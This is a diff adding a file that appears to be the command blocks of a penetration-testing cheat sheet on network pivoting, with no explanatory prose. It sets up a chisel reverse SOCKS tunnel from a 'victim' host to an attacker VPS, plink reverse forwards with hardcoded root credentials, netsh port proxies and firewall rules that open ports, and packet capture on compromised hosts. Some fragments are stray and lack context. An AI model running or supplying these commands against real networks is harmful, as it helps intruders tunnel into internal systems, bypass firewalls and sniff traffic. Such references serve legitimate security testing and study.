@@ -1,0 +1,35 @@
+[ProxyList]
+socks5 localhost 8081
+proxychains nmap -sT 10.10.10.10
+proxychains curl http://10.10.10.10
+(attacker) $ ssh -fNT -i /tmp/id_rsa -L 1080:127.0.0.1:1080 root@IP_VPS
+(vps) $ ./chisel server --tls-key ./key.pem --tls-cert ./cert.pem -p 8443 -reverse
+(victim 1) $ ./chisel client --tls-skip-verify https://IP_VPS:8443 R:socks
+(attacker) $ graftcp-local -listen :2233 -logfile /tmp/toto -loglevel 6 -socks5 127.0.0.1:1080
+(attacker) $ graftcp ./nuclei -u http://10.10.10.10
+listen = :2233
+loglevel = 1
+socks5 = 127.0.0.1:1080
+select_proxy_mode = auto
+~C
+-L 1080:127.0.0.1:1080
+netsh interface portproxy add v4tov4 listenaddress=localaddress listenport=localport connectaddress=destaddress connectport=destport
+netsh interface portproxy add v4tov4 listenport=3340 listenaddress=10.1.1.110 connectport=3389 connectaddress=10.1.1.110
+netsh interface portproxy add v4tov4 listenport=4545 connectaddress=192.168.50.44 connectport=4545
+netsh interface portproxy add v4tov4 listenport=80 connectaddress=192.168.50.44 connectport=80
+netsh advfirewall firewall add rule name="PortForwarding 80" dir=in action=allow protocol=TCP localport=80
+netsh advfirewall firewall add rule name="PortForwarding 80" dir=out action=allow protocol=TCP localport=80
+netsh advfirewall firewall add rule name="PortForwarding 4545" dir=in action=allow protocol=TCP localport=4545
+netsh advfirewall firewall add rule name="PortForwarding 4545" dir=out action=allow protocol=TCP localport=4545
+gost -L=tcp://:2222/192.168.1.1:22 [-F=..]
+plink -R [Port to forward to on your VPS]:localhost:[Port to forward on your local machine] [VPS IP]
+plink -l root -pw toor -R 445:127.0.0.1:445
+tcpdump -w 0001.pcap -i eth0
+tcpdump -A -i eth0
+tcpdump -i eth0 tcp
+tcpdump -i eth0 port 22
+netsh trace start capture=yes report=disabled tracefile=c:\trace.etl maxsize=16384
+netsh trace stop
+netsh trace start capture=yes report=disabled persistent=yes tracefile=c:\trace.etl maxsize=16384
+etl2pcapng.exe c:\trace.etl c:\trace.pcapng
+netsh trace start capture=yes report=disabled Ethernet.Type=IPv4 IPv4.Address=10.200.200.3 tracefile=c:\trace.etl maxsize=16384
